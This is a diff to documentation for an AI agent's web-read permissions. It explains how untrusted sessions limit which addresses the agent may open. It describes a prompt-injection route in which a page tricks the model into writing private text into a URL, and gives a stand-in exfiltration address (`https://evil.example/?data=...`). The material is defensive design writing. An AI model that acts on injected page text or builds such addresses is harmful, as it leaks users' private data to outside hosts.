@@ -45,7 +45,7 @@ To let the agent read your projects, add them to `FS_READ_ROOTS`. To let it chan
 
 The first page an agent reads makes its session untrusted. It can still read on without asking you, as long as it opens an address it was given: one in your message, in an email or webhook, or in a page or search result it read. An address the model put together itself waits for approval, because a page could trick it into writing private text into one (`https://evil.example/?data=...`). Subagents follow the same rule, and get a refusal where the main agent would ask.
 
-`WEB_READ_UNTRUSTED` changes this: `ask` makes every fetch, search and page in an untrusted session wait for approval, and `any` lets it open any public address, which gives up that protection. A search goes to your own search provider, so `links` allows it, but the provider sees the query.
+`WEB_READ_UNTRUSTED` changes this: `ask` makes every fetch, search and page in an untrusted session wait for approval, and `any` lets it open any public address, which gives up that protection. A question mark that ends a sentence is not taken for part of the address. A search goes to your own search provider, so `links` allows it, but the provider sees the query.
 
 ## Browser control
 
